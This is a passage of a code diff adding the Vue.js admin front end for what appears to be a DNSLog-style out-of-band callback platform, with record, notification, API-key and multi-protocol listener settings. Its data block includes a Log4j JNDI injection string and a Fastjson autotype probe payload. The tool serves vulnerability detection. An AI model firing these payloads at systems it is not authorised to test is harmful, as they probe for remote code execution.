+            </div>
+        </div>
+
+        <!-- 添加/编辑记录配置模态框 -->
+        <div id="recordModal" class="modal">
+            <div class="modal-content">
+                <span class="close" @click="closeRecordModal">&times;</span>
+                <h3>{{ editingRecord ? '编辑记录配置' : '添加记录配置' }}</h3>
+                <div class="form-group">
+                    <label>关联域名:</label>
+                    <select v-model="recordForm.domain">
+                        <option value="">选择域名</option>
+                        <option v-for="domain in availableDomains" :key="domain.domain" :value="domain.domain">
+                            {{ domain.domain }}
+                        </option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>子域名:</label>
+                    <input type="text" v-model="recordForm.subdomain" placeholder="例如: test">
+                </div>
+                <div class="form-group">
+                    <label>记录类型:</label>
+                    <select v-model="recordForm.type">
+                        <option value="A">A</option>
+                        <option value="AAAA">AAAA</option>
+                        <option value="CNAME">CNAME</option>
+                        <option value="MX">MX</option>
+                        <option value="TXT">TXT</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>记录值:</label>
+                    <input type="text" v-model="recordForm.value" placeholder="例如: 127.0.0.1">
+                </div>
+                <div class="form-group">
+                    <label>TTL:</label>
+                    <input type="number" v-model="recordForm.ttl" placeholder="300">
+                </div>
+                <div class="form-group">
+                    <label>
+                        <input type="checkbox" v-model="recordForm.is_default">
+                        设为默认配置
+                    </label>
+                </div>
+                <div class="modal-buttons">
+                    <button @click="saveRecord" class="btn btn-modal-save">💾 保存</button>
+                    <button @click="closeRecordModal" class="btn btn-modal-cancel">❌ 取消</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- 添加/编辑默认解析配置模态框 -->
+        <div id="defaultConfigModal" class="modal">
+            <div class="modal-content">
+                <span class="close" @click="closeDefaultConfigModal">&times;</span>
+                <h3>{{ editingDefaultConfig ? '编辑默认解析配置' : '添加默认解析配置' }}</h3>
+                <div class="form-group">
+                    <label>关联域名:</label>
+                    <select v-model="defaultConfigForm.domain">
+                        <option value="">全局默认</option>
+                        <option v-for="domain in availableDomains" :key="domain.domain" :value="domain.domain">
+                            {{ domain.domain }}
+                        </option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>记录类型:</label>
+                    <select v-model="defaultConfigForm.record_type">
+                        <option value="A">A</option>
+                        <option value="AAAA">AAAA</option>
+                        <option value="CNAME">CNAME</option>
+                        <option value="MX">MX</option>
+                        <option value="TXT">TXT</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>记录值:</label>
+                    <input type="text" v-model="defaultConfigForm.record_value" placeholder="例如: 127.0.0.1">
+                </div>
+                <div class="form-group">
+                    <label>TTL:</label>
+                    <input type="number" v-model="defaultConfigForm.ttl" placeholder="300">
+                </div>
+                <div class="form-group">
+                    <label>
+                        <input type="checkbox" v-model="defaultConfigForm.enabled">
+                        启用配置
+                    </label>
+                </div>
+                <div class="modal-buttons">
+                    <button @click="saveDefaultConfig" class="btn btn-modal-save">💾 保存</button>
+                    <button @click="closeDefaultConfigModal" class="btn btn-modal-cancel">❌ 取消</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- 添加/编辑通知配置模态框 -->
+        <div id="notificationModal" class="modal">
+            <div class="modal-content">
+                <span class="close" @click="closeNotificationModal">&times;</span>
+                <h3>{{ editingNotification ? '编辑通知配置' : '添加通知配置' }}</h3>
+                <div class="form-group">
+                    <label>配置名称:</label>
+                    <input type="text" v-model="notificationForm.name" placeholder="例如: 运维群通知">
+                </div>
+                <div class="form-group">
+                    <label>通知类型:</label>
+                    <select v-model="notificationForm.type">
+                        <option value="wechat">企业微信</option>
+                        <option value="dingtalk">钉钉</option>
+                        <option value="feishu">飞书</option>
+                    </select>
+                </div>
+                <div class="form-group">
+                    <label>Webhook地址:</label>
+                    <input type="text" v-model="notificationForm.webhook_url" placeholder="机器人的Webhook地址">
+                </div>
+                <div class="form-group" v-if="notificationForm.type === 'dingtalk'">
+                    <label>加签密钥 (可选):</label>
+                    <input type="text" v-model="notificationForm.secret" placeholder="钉钉机器人的加签密钥">
+                </div>
+                <div class="form-group" v-if="notificationForm.type === 'wechat'">
+                    <label>发送域名（可多选）:</label>
+                    <div style="display: flex; gap: 8px; margin-bottom: 8px;">
+                        <button type="button" class="btn btn-edit" @click="selectAllNotificationDomains">全选</button>
+                        <button type="button" class="btn btn-modal-cancel" @click="notificationForm.selected_domains = []">清空（发送全部）</button>
+                    </div>
+                    <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(180px, 1fr)); gap: 8px; max-height: 180px; overflow-y: auto; padding: 10px; border: 1px solid #ddd; border-radius: 6px;">
+                        <label v-for="domain in domains" :key="domain.id" style="display: flex; align-items: center; gap: 6px; margin: 0;">
+                            <input type="checkbox" :value="domain.domain" v-model="notificationForm.selected_domains" style="width: auto;">
+                            <span>{{ domain.domain }}</span>
+                        </label>
+                        <span v-if="domains.length === 0" style="color: #888;">暂无域名配置</span>
+                    </div>
+                    <small style="color: #666; font-size: 12px;">不选择任何域名时，默认发送全部已配置域名的 DNS 告警。</small>
+                </div>
+                <div class="form-group">
+                    <label>检查间隔 (秒):</label>
+                    <input type="number" v-model="notificationForm.check_interval" placeholder="5" min="1" max="3600">
+                    <small style="color: #666; font-size: 12px;">设置通知服务检查新记录的时间间隔，单位为秒</small>
+                </div>
+                <div class="form-group">
+                    <label style="display: flex; align-items: center;">
+                        <input type="checkbox" v-model="notificationForm.enabled" style="width: auto; margin-right: 8px;"> 启用通知
+                    </label>
+                </div>
+                <div class="modal-buttons">
+                    <button @click="saveNotification" class="btn btn-modal-save">💾 保存</button>
+                    <button @click="closeNotificationModal" class="btn btn-modal-cancel">❌ 取消</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        new Vue({
+            el: '#app',
+            data: {
+                isLoggedIn: false,
+                activeTab: 'dns', // 默认显示DNS查询页面
+                activeSubTab: 'domains', // 管理页面的子标签
+                logTab: 'dns', // 系统日志的子标签
+                domains: [],
+                recordConfigs: [],
+                defaultConfigs: [],
+                dnsRecords: [],
+                ssrfRecords: [],
+                rmiRecords: [],
+                ldapRecords: [],
+                notifications: [],
+                apiKeys: [],
+                apiKeyName: '',
+                newAPIKey: '',
+                // 分页相关数据
+                pagination: {
+                    dns: {
+                        page: 1,
+                        pageSize: 20,
+                        total: 0,
+                        totalPages: 0
+                    },
+                    ssrf: {
+                        page: 1,
+                        pageSize: 20,
+                        total: 0,
+                        totalPages: 0
+                    },
+                    rmi: {
+                        page: 1,
+                        pageSize: 20,
+                        total: 0,
+                        totalPages: 0
+                    },
+                    ldap: {
+                        page: 1,
+                        pageSize: 20,
+                        total: 0,
+                        totalPages: 0
+                    }
+                },
+                randomPrefixes: {
+                    prefixes: {},
+                    port: 0,
+                    urls: {}
+                },
+                // DNS查询页面数据
+                selectedDomain: '',
+                availableDomains: [],
+                randDomain: '',
+                payload: {
+                    "Log4j": "${jndi:ldap://domain:9999/aaa}",
+                    "Fastjson": '{"@type":"java.net.Inet4Address","val":"domain"}'
+                },
+                newDomain: {
+                    domain: ''
+                },
+                recordForm: {
+                    subdomain: '',
+                    type: 'A',
+                    value: '',
+                    ttl: 300,
+                    domain: '',
+                    is_default: false
+                },
+                editingRecord: null,
+                defaultConfigForm: {
+                    domain: '',
+                    record_type: 'A',
+                    record_value: '',
+                    ttl: 300,
+                    enabled: true
+                },
+                editingDefaultConfig: null,
+                notificationForm: {
+                    name: '',
+                    type: 'wechat',
+                    webhook_url: '',
+                    secret: '',
+                    enabled: true,
+                    check_interval: 5,
+                    selected_domains: []
+                },
+                editingNotification: null,
+                // 多协议配置相关
+                multiProtocolConfig: {
+                    enable: false,
+                    ssrf_port: 8001,
+                    rmi_port: 1099,
+                    ldap_port: 389
+                },
+                multiProtocolStatus: null,
+                // 自动刷新相关
+                autoRefresh: {
+                    enabled: false,
+                    interval: 10, // 默认10秒
+                    timers: {
+                        dns: null,
+                        ssrf: null,
+                        rmi: null,
+                        ldap: null
+                    }
+                }
+            },
+            methods: {
+                checkAuth() {
+                    const jwtToken = localStorage.getItem("jwt_token");
+                    if (!jwtToken) {
+                        window.location.href = "/login";
+                        return;
+                    }
+                    
+                    // 验证JWT token
+                    axios.get("/api/verify-jwt", {
+                        headers: this.getAuthHeaders()
+                    }).then(res => {
+                        if (res.data.code === 200) {
+                            this.isLoggedIn = true;
+                            this.loadDomains();
+                            this.loadRecordConfigs();
+                            this.loadDefaultConfigs();
+                            this.loadDnsRecords();
+                            this.loadRandomPrefixes();
+                        } else {
+                            localStorage.removeItem("jwt_token");
+                            window.location.href = "/login";
+                        }
+                    }).catch(error => {
+                        console.error("JWT验证失败:", error);
+                        localStorage.removeItem("jwt_token");
+                        window.location.href = "/login";
+                    });
+                },
+                loadDefaultConfigs() {
+                    axios.get('/api/default-configs', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.defaultConfigs = response.data.data || [];
+                        }
+                    });
+                },
+                logout() {
+                    localStorage.removeItem("jwt_token");
+                    window.location.href = "/login";
+                },
+                getAuthHeaders() {
+                    const jwtToken = localStorage.getItem("jwt_token");
+                    // 优先使用登录时保存的BA认证信息，如果没有则使用模板变量
+                    const basicAuthCredentials = localStorage.getItem("basicAuthCredentials") || window.basicAuthCredentials;
+                    
+                    return {
+                        'Authorization': 'Basic ' + basicAuthCredentials,
+                        'X-JWT-Token': jwtToken
+                    };
+                },
+                loadDomains() {
+                    axios.get('/api/domains', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.domains = response.data.data || [];
+                            // 只在管理页面时更新availableDomains为对象格式
+                            // DNS页面有自己的loadAvailableDomains方法来设置字符串格式
+                            if (this.activeTab === 'admin') {
+                                // 更新可用域名列表，保持对象结构以兼容模态框选择器
+                                this.availableDomains = this.domains.filter(domain => domain.enabled);
+                                
+                                // 如果没有选中的域名，默认选择第一个
+                                if (!this.selectedDomain && this.availableDomains.length > 0) {
+                                    this.selectedDomain = this.availableDomains[0].domain;
+                                }
+                            }
+                        }
+                    });
+                },
+                loadRecordConfigs() {
+                    axios.get('/api/records', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.recordConfigs = response.data.data || [];
+                        }
+                    });
+                },
+                loadDnsRecords(page = 1) {
+                    this.pagination.dns.page = page;
+                    // 构建查询URL，添加分页参数
+                    let url = '/api/dns-records?page=' + page + '&page_size=' + this.pagination.dns.pageSize;
+                    if (this.selectedDomain) {
+                        url += '&domain=' + encodeURIComponent(this.selectedDomain);
+                    }
+                    
+                    axios.get(url, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            const result = response.data.data;
+                            this.applyPaginatedResult('dns', 'dnsRecords', result);
+                        }
+                    });
+                },
+                loadSSRFRecords(page = 1) {
+                    this.pagination.ssrf.page = page;
+                    let url = '/api/ssrf-records?page=' + page + '&page_size=' + this.pagination.ssrf.pageSize;
+                    
+                    axios.get(url, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            const result = response.data.data;
+                            this.applyPaginatedResult('ssrf', 'ssrfRecords', result);
+                        }
+                    });
+                },
+                loadRMIRecords(page = 1) {
+                    this.pagination.rmi.page = page;
+                    let url = '/api/rmi-records?page=' + page + '&page_size=' + this.pagination.rmi.pageSize;
+                    
+                    axios.get(url, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            const result = response.data.data;
+                            this.applyPaginatedResult('rmi', 'rmiRecords', result);
+                        }
+                    });
+                },
+                loadLDAPRecords(page = 1) {
+                    this.pagination.ldap.page = page;
+                    let url = '/api/ldap-records?page=' + page + '&page_size=' + this.pagination.ldap.pageSize;
+                    
+                    axios.get(url, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            const result = response.data.data;
+                            this.applyPaginatedResult('ldap', 'ldapRecords', result);
+                        }
+                    });
+                },
+                loadRandomPrefixes() {
+                    axios.get('/api/random-prefixes', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.randomPrefixes = response.data.data || {};
+                        }
+                    }).catch(error => {
+                        console.error("获取随机前缀失败:", error);
+                    });
+                },
+                // 生成随机域名和载荷
+                genPayload() {
+                    if (!this.selectedDomain) {
+                        alert('请先选择一个域名');
+                        return;
+                    }
+                    
+                    // 生成随机字符串
+                    const randomStr = () => {
+                        const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+                        let result = '';
+                        for (let i = 0; i < 8; i++) {
+                            result += chars.charAt(Math.floor(Math.random() * chars.length));
+                        }
+                        return result;
+                    };
+                    
+                    let currentDomain = this.selectedDomain;
+                    let randDomain = randomStr() + "." + currentDomain;
+                    
+                    // 更新随机域名
+                    this.randDomain = randDomain;
+                    
+                    // 复制到剪贴板
+                    let domUrl = document.createElement("input");
+                    domUrl.value = randDomain;
+                    domUrl.id = "creatDom";
+                    document.body.appendChild(domUrl);
+                    domUrl.select();
+                    document.execCommand("Copy");
+                    let creatDom = document.getElementById("creatDom");
+                    creatDom.parentNode.removeChild(creatDom);
+                    
+                    alert("随机域名已复制到剪贴板: " + randDomain);
+                },
+                // 刷新DNS记录
+                refreshDnsRecords() {
+                    this.loadDnsRecords();
+                },
+                // 清空DNS记录
+                clearDnsRecords() {
+                    if (confirm('确定要清空所有DNS记录吗？')) {
+                        axios.get("/api/clean", {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadDnsRecords();
+                                alert('DNS记录已清空');
+                            }
+                        });
+                    }
+                },
+                // 域名选择变化处理
+                onDomainChange() {
+                    this.randDomain = ''; // 清空之前的随机域名
+                    this.generateRandomDomain(); // 生成新的随机域名
+                    this.loadDnsRecords(); // 重新加载DNS记录
+                },
+                showAddDomainModal() {
+                    document.getElementById('addDomainModal').style.display = 'block';
+                },
+                closeAddDomainModal() {
+                    document.getElementById('addDomainModal').style.display = 'none';
+                    this.newDomain = { domain: '' };
+                },
+                addDomain() {
+                    axios.post('/api/domains', this.newDomain, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.loadDomains();
+                            this.closeAddDomainModal();
+                            alert('域名添加成功');
+                        } else {
+                            alert('添加失败: ' + response.data.message);
+                        }
+                    });
+                },
+                toggleDomainStatus(domain) {
+                    axios.put('/api/domains/status', 
+                        { id: domain.id, enabled: !domain.enabled }, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.loadDomains();
+                        }
+                    });
+                },
+                deleteDomain(domainId) {
+                    if (confirm('确定要删除这个域名吗？删除后将无法恢复！')) {
+                        axios.delete(`/api/domains/${domainId}`, {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadDomains();
+                                alert('域名删除成功');
+                            } else {
+                                alert('删除失败: ' + response.data.message);
+                            }
+                        });
+                    }
+                },
+                showAddRecordModal() {
+                    this.editingRecord = null;
+                    this.recordForm = {
+                        subdomain: '',
+                        type: 'A',
+                        value: '',
+                        ttl: 300,
+                        domain: '',
+                        is_default: false
+                    };
+                    document.getElementById('recordModal').style.display = 'block';
+                },
+                editRecord(record) {
+                    this.editingRecord = record;
+                    this.recordForm = {
+                        domain: record.domain || '',
+                        subdomain: record.subdomain || '',
+                        type: record.record_type || 'A',
+                        value: record.record_value || '',
+                        ttl: record.ttl || 300,
+                        is_default: record.is_default || false
+                    };
+                    document.getElementById('recordModal').style.display = 'block';
+                },
+                closeRecordModal() {
+                    document.getElementById('recordModal').style.display = 'none';
+                    this.editingRecord = null;
+                },
+                saveRecord() {
+                    const url = this.editingRecord 
+                        ? `/api/records/${this.editingRecord.id}`
+                        : '/api/records';
+                    const method = this.editingRecord ? 'put' : 'post';
+                    
+                    axios[method](url, this.recordForm, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.loadRecordConfigs();
+                            this.closeRecordModal();
+                            alert(this.editingRecord ? '记录更新成功' : '记录添加成功');
+                        } else {
+                            alert('保存失败: ' + response.data.message);
+                        }
+                    });
+                },
+                deleteRecord(id) {
+                    if (confirm('确定要删除这个记录配置吗？')) {
+                        axios.delete(`/api/records/${id}`, {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadRecordConfigs();
+                                alert('删除成功');
+                            }
+                        });
+                    }
+                },
+                // 默认解析配置相关方法
+                showAddDefaultConfigModal() {
+                    this.editingDefaultConfig = null;
+                    this.defaultConfigForm = {
+                        domain: '',
+                        record_type: 'A',
+                        record_value: '',
+                        ttl: 300,
+                        enabled: true
+                    };
+                    document.getElementById('defaultConfigModal').style.display = 'block';
+                },
+                editDefaultConfig(config) {
+                    this.editingDefaultConfig = config;
+                    this.defaultConfigForm = { ...config };
+                    document.getElementById('defaultConfigModal').style.display = 'block';
+                },
+                closeDefaultConfigModal() {
+                    document.getElementById('defaultConfigModal').style.display = 'none';
+                    this.editingDefaultConfig = null;
+                },
+                saveDefaultConfig() {
+                    const url = this.editingDefaultConfig 
+                        ? `/api/default-configs/${this.editingDefaultConfig.id}`
+                        : '/api/default-configs';
+                    const method = this.editingDefaultConfig ? 'put' : 'post';
+                    
+                    axios[method](url, this.defaultConfigForm, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.loadDefaultConfigs();
+                            this.closeDefaultConfigModal();
+                            alert(this.editingDefaultConfig ? '默认配置更新成功' : '默认配置添加成功');
+                        } else {
+                            alert('保存失败: ' + response.data.message);
+                        }
+                    });
+                },
+                deleteDefaultConfig(id) {
+                    if (confirm('确定要删除这个默认解析配置吗？')) {
+                        axios.delete(`/api/default-configs/${id}`, {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadDefaultConfigs();
+                                alert('删除成功');
+                            }
+                        });
+                    }
+                },
+                clearDnsRecords() {
+                    if (confirm('确定要清空所有DNS记录吗？')) {
+                        axios.get('/api/dns-records/clear', {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.dnsRecords = []; // 立即清空前端显示
+                                alert('DNS记录已清空');
+                                this.loadDnsRecords(); // 重新加载确认
+                            } else {
+                                alert('清空失败: ' + (response.data.msg || response.data.message || '未知错误'));
+                            }
+                        }).catch(error => {
+                            console.error('清空DNS记录失败:', error);
+                            alert('清空失败: ' + (error.response?.data?.msg || error.message || '网络错误'));
+                        });
+                    }
+                },
+                clearSSRFRecords() {
+                    if (confirm('确定要清空所有SSRF日志吗？')) {
+                        axios.get('/api/ssrf-records/clear', {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadSSRFRecords();
+                                alert('SSRF日志清空成功');
+                            } else {
+                                alert('清空失败: ' + (response.data.msg || '未知错误'));
+                            }
+                        }).catch(error => {
+                            console.error('清空SSRF记录失败:', error);
+                            alert('清空失败: ' + (error.response?.data?.msg || error.message || '网络错误'));
+                        });
+                    }
+                },
+                clearRMIRecords() {
+                    if (confirm('确定要清空所有RMI日志吗？')) {
+                        axios.get('/api/rmi-records/clear', {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadRMIRecords();
+                                alert('RMI日志清空成功');
+                            } else {
+                                alert('清空失败: ' + (response.data.msg || '未知错误'));
+                            }
+                        }).catch(error => {
+                            console.error('清空RMI记录失败:', error);
+                            alert('清空失败: ' + (error.response?.data?.msg || error.message || '网络错误'));
+                        });
+                    }
+                },
+                clearLDAPRecords() {
+                    if (confirm('确定要清空所有LDAP日志吗？')) {
+                        axios.get('/api/ldap-records/clear', {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadLDAPRecords();
+                                alert('LDAP日志清空成功');
+                            } else {
+                                alert('清空失败: ' + (response.data.msg || '未知错误'));
+                            }
+                        }).catch(error => {
+                            console.error('清空LDAP记录失败:', error);
+                            alert('清空失败: ' + (error.response?.data?.msg || error.message || '网络错误'));
+                        });
+                    }
+                },
+                formatTime(timestamp) {
+                    if (!timestamp || timestamp === 0) return '';
+                    
+                    let date;
+                    
+                    // 处理不同类型的时间输入
+                    if (typeof timestamp === 'string') {
+                        // 如果是字符串，尝试直接解析
+                        date = new Date(timestamp);
+                    } else if (typeof timestamp === 'number') {
+                        // 如果是数字，判断是秒级还是毫秒级时间戳
+                        let time = timestamp;
+                        if (timestamp < 10000000000) {
+                            time = timestamp * 1000; // 转换为毫秒级
+                        }
+                        date = new Date(time);
+                    } else {
+                        return '';
+                    }
+                    
+                    // 检查日期是否有效
+                    if (isNaN(date.getTime())) {
+                        return "Invalid Date";
+                    }
+                    
+                    // 检查是否是1970年（可能是无效的时间戳）
+                    if (date.getFullYear() === 1970) {
+                        return "无效时间";
+                    }
+                    
+                    // 使用本地化格式
+                    return date.toLocaleString('zh-CN', {
+                        year: 'numeric',
+                        month: '2-digit',
+                        day: '2-digit',
+                        hour: '2-digit',
+                        minute: '2-digit',
+                        second: '2-digit',
+                        hour12: false
+                    });
+                },
+                // 通知配置相关方法
+                loadNotifications() {
+                    axios.get('/api/notifications', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.notifications = response.data.data || [];
+                        }
+                    });
+                },
+                showAddNotificationModal() {
+                    this.editingNotification = null;
+                    this.notificationForm = {
+                        name: '',
+                        type: 'wechat',
+                        webhook_url: '',
+                        secret: '',
+                        enabled: true,
+                        check_interval: 5,
+                        selected_domains: []
+                    };
+                    document.getElementById('notificationModal').style.display = 'block';
+                },
+                editNotification(notification) {
+                    this.editingNotification = notification;
+                    this.notificationForm = {
+                        ...notification,
+                        selected_domains: Array.isArray(notification.selected_domains)
+                            ? [...notification.selected_domains]
+                            : []
+                    };
+                    document.getElementById('notificationModal').style.display = 'block';
+                },
+                closeNotificationModal() {
+                    document.getElementById('notificationModal').style.display = 'none';
+                    this.editingNotification = null;
+                },
+                saveNotification() {
+                    const url = this.editingNotification 
+                        ? `/api/notifications/${this.editingNotification.id}`
+                        : '/api/notifications';
+                    const method = this.editingNotification ? 'put' : 'post';
+                    
+                    // 确保 check_interval 是数字类型
+                    const formData = { ...this.notificationForm };
+                    formData.check_interval = parseInt(formData.check_interval) || 5;
+                    formData.selected_domains = Array.isArray(formData.selected_domains)
+                        ? formData.selected_domains
+                        : [];
+                    
+                    axios[method](url, formData, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.loadNotifications();
+                            this.closeNotificationModal();
+                            alert(this.editingNotification ? '通知配置更新成功' : '通知配置添加成功');
+                        } else {
+                            alert('保存失败: ' + response.data.msg);
+                        }
+                    }).catch(error => {
+                        console.error('保存通知配置失败:', error);
+                        alert('保存失败: ' + (error.response?.data?.msg || error.message));
+                    });
+                },
+                notificationDomainText(notification) {
+                    const selected = notification.selected_domains;
+                    return Array.isArray(selected) && selected.length > 0
+                        ? selected.join('、')
+                        : '全部域名';
+                },
+                selectAllNotificationDomains() {
+                    this.notificationForm.selected_domains = this.domains.map(domain => domain.domain);
+                },
+                loadAPIKeys() {
+                    axios.get('/api/api-keys', {headers: this.getAuthHeaders()}).then(response => {
+                        if (response.data.code === 200) this.apiKeys = response.data.data || [];
+                    });
+                },
+                createAPIKey() {
+                    const name = this.apiKeyName.trim();
+                    if (!name) { alert('请输入密钥名称'); return; }
+                    axios.post('/api/api-keys', {name: name}, {headers: this.getAuthHeaders()}).then(response => {
+                        if (response.data.code === 200) {
+                            this.newAPIKey = response.data.data.api_key;
+                            this.apiKeyName = '';
+                            this.loadAPIKeys();
+                        }
+                    }).catch(error => alert('创建失败: ' + (error.response?.data?.msg || error.message)));
+                },
+                toggleAPIKey(key) {
+                    axios.put(`/api/api-keys/${key.id}/status`, {enabled: !key.enabled}, {headers: this.getAuthHeaders()}).then(() => this.loadAPIKeys());
+                },
+                deleteAPIKey(id) {
+                    if (!confirm('删除后该 API Key 将立即失效，确定删除吗？')) return;
+                    axios.delete(`/api/api-keys/${id}`, {headers: this.getAuthHeaders()}).then(() => this.loadAPIKeys());
+                },
+                copyAPIKey(value) {
+                    if (navigator.clipboard) navigator.clipboard.writeText(value);
+                    else this.fallbackCopyTextToClipboard(value);
+                },
+                apiExampleURL() {
+                    const domain = this.domains.length > 0 ? this.domains[0].domain : 'example.com';
+                    return `${window.location.origin}/api/v1/dns-records?domain=${encodeURIComponent(domain)}&query=token.${encodeURIComponent(domain)}`;
+                },
+                deleteNotification(id) {
+                    if (confirm('确定要删除这个通知配置吗？')) {
+                        axios.delete(`/api/notifications/${id}`, {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                this.loadNotifications();
+                                alert('删除成功');
+                            }
+                        });
+                    }
+                },
+                getTypeDisplayName(type) {
+                    const typeMap = {
+                        'wechat': '企业微信',
+                        'dingtalk': '钉钉',
+                        'feishu': '飞书'
+                    };
+                    return typeMap[type] || type;
+                },
+                // 多协议配置相关方法
+                loadMultiProtocolConfig() {
+                    axios.get('/api/multi-protocol-config', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.multiProtocolConfig = response.data.data;
+                        } else {
+                            alert('加载配置失败: ' + response.data.msg);
+                        }
+                    }).catch(error => {
+                        console.error('加载多协议配置失败:', error);
+                        alert('加载配置失败: ' + (error.response?.data?.msg || error.message));
+                    });
+                },
+                saveMultiProtocolConfig() {
+                    // 确保端口号是整数类型
+                    const configToSend = {
+                        enable: this.multiProtocolConfig.enable,
+                        ssrf_port: parseInt(this.multiProtocolConfig.ssrf_port),
+                        rmi_port: parseInt(this.multiProtocolConfig.rmi_port),
+                        ldap_port: parseInt(this.multiProtocolConfig.ldap_port)
+                    };
+
+                    // 验证端口范围
+                    if (configToSend.ssrf_port < 1 || configToSend.ssrf_port > 65535) {
+                        alert('SSRF端口必须在1-65535范围内');
+                        return;
+                    }
+                    if (configToSend.rmi_port < 1 || configToSend.rmi_port > 65535) {
+                        alert('RMI端口必须在1-65535范围内');
+                        return;
+                    }
+                    if (configToSend.ldap_port < 1 || configToSend.ldap_port > 65535) {
+                        alert('LDAP端口必须在1-65535范围内');
+                        return;
+                    }
+
+                    // 检查端口冲突
+                    const ports = [configToSend.ssrf_port, configToSend.rmi_port, configToSend.ldap_port];
+                    const uniquePorts = [...new Set(ports)];
+                    if (ports.length !== uniquePorts.length) {
+                        alert('端口不能重复');
+                        return;
+                    }
+
+                    axios.put('/api/multi-protocol-config', configToSend, {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            alert('多协议配置保存成功！' + response.data.msg);
+                            this.showMultiProtocolStatus();
+                        } else {
+                            // 显示详细的错误信息
+                            let errorMsg = '保存失败: ' + response.data.msg;
+                            if (response.data.data && response.data.data.details) {
+                                errorMsg += '\n详细信息: ' + response.data.data.details;
+                            }
+                            alert(errorMsg);
+                        }
+                    }).catch(error => {
+                        console.error('保存多协议配置失败:', error);
+                        let errorMsg = '保存失败: ';
+                        if (error.response?.data?.msg) {
+                            errorMsg += error.response.data.msg;
+                            // 如果有详细的端口冲突信息
+                            if (error.response.data.data && error.response.data.data.details) {
+                                errorMsg += '\n详细信息: ' + error.response.data.data.details;
+                            }
+                        } else {
+                            errorMsg += error.message;
+                        }
+                        alert(errorMsg);
+                    });
+                },
+                showMultiProtocolStatus() {
+                    axios.get('/api/multi-protocol-status', {
+                        headers: this.getAuthHeaders()
+                    }).then(response => {
+                        if (response.data.code === 200) {
+                            this.multiProtocolStatus = response.data.data;
+                        } else {
+                            alert('获取状态失败: ' + response.data.msg);
+                        }
+                    }).catch(error => {
+                        console.error('获取多协议状态失败:', error);
+                        alert('获取状态失败: ' + (error.response?.data?.msg || error.message));
+                    });
+                },
+                resetMultiProtocolConfig() {
+                    if (confirm('确定要重置多协议配置为默认值吗？')) {
+                        this.multiProtocolConfig = {
+                            enable: false,
+                            ssrf_port: 8001,
+                            rmi_port: 1099,
+                            ldap_port: 389
+                        };
+                    }
+                },
+                restartMultiProtocolServer() {
+                    if (confirm('确定要重启多协议服务器吗？这将重新加载最新的配置。')) {
+                        axios.post('/api/multi-protocol-restart', {}, {
+                            headers: this.getAuthHeaders()
+                        }).then(response => {
+                            if (response.data.code === 200) {
+                                alert(response.data.msg);
+                                // 延迟3秒后自动刷新状态
+                                setTimeout(() => {
+                                    this.showMultiProtocolStatus();
+                                }, 3000);
+                            } else {
+                                alert('重启失败: ' + response.data.msg);
+                            }
+                        }).catch(error => {
+                            console.error('重启多协议服务器失败:', error);
+                            alert('重启失败: ' + (error.response?.data?.msg || error.message));
+                        });
+                    }
+                },
+                copyToClipboard(text) {
+                    if (navigator.clipboard && window.isSecureContext) {
+                        // 使用现代API
+                        navigator.clipboard.writeText(text).then(() => {
+                            alert('地址已复制到剪贴板');
+                        }).catch(err => {
+                            console.error('复制失败:', err);
+                            this.fallbackCopyTextToClipboard(text);
+                        });
+                    } else {
+                        // 降级方案
+                        this.fallbackCopyTextToClipboard(text);
+                    }
+                },
+                fallbackCopyTextToClipboard(text) {
+                    const textArea = document.createElement("textarea");
+                    textArea.value = text;
+                    textArea.style.top = "0";
+                    textArea.style.left = "0";
+                    textArea.style.position = "fixed";
+                    document.body.appendChild(textArea);
+                    textArea.focus();
+                    textArea.select();
+                    try {
+                        const successful = document.execCommand('copy');
+                        if (successful) {
+                            alert('地址已复制到剪贴板');
+                        } else {
